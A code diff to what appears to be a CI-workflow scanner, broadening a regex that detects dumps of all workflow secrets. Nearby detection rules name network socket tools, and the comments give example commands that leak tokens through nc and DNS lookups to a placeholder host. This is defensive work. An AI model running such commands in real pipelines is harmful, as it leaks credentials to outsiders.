@@ -236,7 +236,7 @@ const UNSUPPORTED_TEXT = {
     // A secret piped into a raw socket: echo $NPM_TOKEN | nc x.example 80. Nothing logs in that way.
     secretToSocket: remembered(gated(CI_SECRET_TEXT, new RegExp(String.raw`${CI_SECRET}${CMD}${PIPE}(nc|ncat|netcat|socat|telnet)\b`))),
     // Every secret of the workflow at once: ${{ toJSON(secrets) }}.
-    secretsDump: /\$\{\{(?:(?!\}\})[^\n]){0,200}\btojson\(\s*secrets\s*\)|\$\{\{\s*secrets\s*\}\}/,
+    secretsDump: /\$\{\{(?:(?!\}\})[\s\S]){0,200}\btojson\(\s*secrets\s*\)|\$\{\{\s*secrets\s*\}\}/,
     // A secret in a DNS query name: nslookup $TOKEN.x.example, dig ${{ secrets.NPM_TOKEN }}.x.example.
     dnsExfiltration: remembered(gated(CI_SECRET_TEXT, new RegExp(String.raw`(?<![\w./-])(nslookup|dig|drill|resolve-dnsname)\b${CMD}${CI_SECRET}`))),
     // A secret printed encoded, which gets it past log masking: a step that is only
